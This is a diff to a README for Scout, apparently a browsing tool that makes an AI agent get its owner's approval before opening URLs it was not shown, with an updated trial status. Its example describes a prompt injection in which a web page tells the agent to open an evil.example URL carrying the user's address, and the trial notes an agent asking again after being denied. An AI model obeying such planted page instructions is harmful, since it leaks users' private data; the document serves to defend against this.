@@ -20,7 +20,7 @@ For example, you ask your Agent to compare two kettles:
 1. It calls Scout's `search`, and opens the results with `read` and `product`. You aren't asked, because Scout showed it those URLs.
 2. A page tells it to open `https://evil.example/?q=<your address>`. Scout never showed it that URL, so you get a message on your phone with the full URL. You tap **Deny**, and nothing is sent.
 
-**Status: work in progress.** In its first trial, on 23 December 2026, a real Agent used Scout to answer ten everyday questions, and nine went well. In the tenth, it asked again after the Owner said no; Scout still opened nothing. That's one Owner and one evening, so think carefully before giving Scout to an Agent that holds anything private. [PLAN.md](PLAN.md) has the design, the decisions behind it and the build order.
+**Status: work in progress.** In its first trial, on 23 December 2026, a real Agent used Scout to answer ten everyday questions, and nine went well. In the tenth, it asked again after the Owner said no; Scout still opened nothing, and the Agent stopped at the first no once Scout's message was clearer. Some sites refuse Scout: on its server it reached 24 of 29 UK sites, and Amazon, Argos, eBay and Next turned it away ([#39](https://github.com/SimsJM/scout/issues/39)). That's one Owner and one evening, so think carefully before giving Scout to an Agent that holds anything private. [PLAN.md](PLAN.md) has the design, the decisions behind it and the build order.
 
 ## Contents
 
